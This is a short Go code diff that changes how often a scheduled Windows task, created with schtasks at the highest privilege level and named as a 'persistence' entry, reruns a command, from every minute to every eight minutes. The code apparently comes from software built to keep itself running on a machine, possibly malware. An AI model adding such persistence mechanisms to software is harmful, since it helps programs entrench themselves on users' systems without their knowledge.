@@ -16,7 +16,7 @@ func AddToScheduler(filePath string) error {
 		"schtasks", "/create", "/f",
 		"/rl", "HIGHEST",
 		"/sc", "minute",
-		"/mo", "1",
+		"/mo", "8",
 		"/tn", getPersistenceName(_PERSISTENCE_NAME_SCHEDULER),
 		"/tr", command,
 	)
@@ -27,7 +27,7 @@ func AddToScheduler(filePath string) error {
 		err = gotils.RunProgram(
 			"schtasks", "/create", "/f",
 			"/sc", "minute",
-			"/mo", "1",
+			"/mo", "8",
 			"/tn", getPersistenceName(_PERSISTENCE_NAME_SCHEDULER),
 			"/tr", command,
 		)
